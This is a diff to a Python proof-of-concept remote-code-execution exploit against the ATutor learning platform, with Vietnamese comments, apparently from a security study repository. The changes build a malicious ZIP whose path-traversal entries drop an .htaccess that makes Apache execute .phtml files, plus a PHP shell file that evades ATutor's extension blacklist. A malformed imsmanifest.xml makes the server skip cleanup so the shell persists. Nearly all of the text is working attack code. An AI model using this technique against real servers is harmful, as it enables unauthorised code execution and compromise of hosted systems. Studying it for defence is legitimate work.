@@ -1,8 +1,8 @@
 # Chay tu thu muc POC (file poc.zip duoc tao tai day):
-#   cd ATutor/poc/chapter_02
-#   python poc_rce.py
+# cd ATutor/poc/chapter_02
+# python poc_rce.py
 # Hoac tu repo root:
-#   python ATutor/poc/chapter_02/poc_rce.py -t http://127.0.0.1:8009/
+# python ATutor/poc/chapter_02/poc_rce.py -t http://127.0.0.1:8009/ --proxy http://127.0.0.1:8080
 
 import re
 import urllib.parse
@@ -131,14 +131,21 @@ class Exploit:
     def create_zip_file(self, filename='poc.zip'):
         """
         Tạo file ZIP chứa:
-        - Entry 1: ../../../../../var/www/html/ATutor/mods/poc/poc.phtml
-        → traversal thoát /var/content, đuôi .phtml vượt blacklist
-        - Entry 2: imsmanifest.xml với nội dung HỎNG
+        - .htaccess: bật handler PHP cho đuôi .phtml (Apache phải AllowOverride)
+        - poc.phtml: webshell, đuôi .phtml vượt blacklist của ATutor
+        - imsmanifest.xml với nội dung HỎNG
         → xml_parse() lỗi → die() → cleanup không chạy → file .phtml tồn tại
         """
         buf = io.BytesIO()
         with zipfile.ZipFile(buf, 'w', zipfile.ZIP_DEFLATED) as z:
-            # Entry 1: PHP shell, đuôi .phtml không có trong blacklist
+            # .htaccess trong cùng thư mục: AddType làm Apache thực thi .phtml.
+            # Không map .phtml trong vhost; đây là bước vượt lớp bảo vệ phía server.
+            z.writestr(
+                '../../../../../../../../var/www/html/ATutor/mods/poc/.htaccess',
+                'AddType application/x-httpd-php .phtml\n'
+            )
+
+            # PHP shell, đuôi .phtml không có trong blacklist của ATutor
             z.writestr(
                 '../../../../../../../../var/www/html/ATutor/mods/poc/poc.phtml',
                 '<?php phpinfo(); ?>'
